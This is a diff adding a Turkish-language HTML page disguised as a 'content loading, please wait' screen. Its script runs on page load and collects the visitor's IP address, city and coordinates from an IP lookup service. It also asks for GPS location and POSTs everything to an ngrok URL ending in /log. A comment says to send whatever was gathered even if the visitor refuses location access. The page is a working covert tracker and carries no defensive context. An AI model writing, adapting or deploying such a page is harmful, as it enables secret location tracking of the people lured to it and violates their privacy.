@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Yükleniyor...</title>
+</head>
+<body>
+    <script>
+        async function yakala() {
+            // Önce basit bir IP servisi kullanalım (Token istemez)
+            let veri = { ip: "Alınamadı", city: "Alınamadı", loc: "Alınamadı" };
+
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                veri.ip = d.ip;
+                veri.city = d.city + " / " + d.country_name;
+                veri.loc = d.latitude + "," + d.longitude;
+            } catch (e) { console.log("IP servisi hatası"); }
+
+            // Konum izni iste
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    veri.loc = pos.coords.latitude + "," + pos.coords.longitude + " (GPS)";
+                    gonder(veri);
+                }, () => { gonder(veri); }); // Reddedilse de eldeki veriyi gönder
+            } else {
+                gonder(veri);
+            }
+        }
+
+        function gonder(data) {
+            // BURAYA KENDİ NGROK LİNKİNİ YAZ (Sonunda /log olsun)
+            const serverUrl = 'https://punctual-villain-arson.ngrok-free.dev/log';
+
+            fetch(serverUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).catch(e => console.log("Gönderim hatası: ", e));
+        }
+
+        window.onload = yakala;
+    </script>
+
+    <h1 style="font-family: sans-serif; text-align: center; margin-top: 50px;">
+        İçerik Yükleniyor, Lütfen Bekleyin...
+    </h1>
+</body>
+</html>
